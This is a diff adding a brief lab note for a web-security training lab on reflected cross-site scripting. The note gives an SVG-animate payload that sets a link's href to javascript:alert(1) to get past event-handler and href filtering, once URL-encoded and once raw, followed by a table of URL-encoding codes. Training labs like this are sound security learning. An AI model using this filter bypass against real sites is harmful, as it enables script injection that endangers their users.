@@ -1,0 +1,16 @@
+### LAB: Reflected XSS with event handlers and href attributes blocked
+1. Enter this URL into the browser:
+https://0a3200de039970ac82dd12ed007f00e6.web-security-academy.net/?search=%3Csvg%3E%3Ca%3E%3Canimate+attributeName%3Dhref+values%3Djavascript%3Aalert(1)+%2F%3E%3Ctext+x%3D20+y%3D20%3EClick%20me%3C%2Ftext%3E%3C%2Fa%3E
+2. or enter:
+		<svg><a><animate attributeName=href values=javascript:alert(1) /><text x=20 y=20>Click me</text></a></svg>
+		
+		1. %20  - space
+2. %22  -  double quote "
+3. %27  -  single quote '
+4. %3C - <  less than
+5. %3E  -  >  greater than
+6. %2F  -  /  forward slash
+7. %3D -  = equal sign
+8. %3A  -  : colon 
+
+
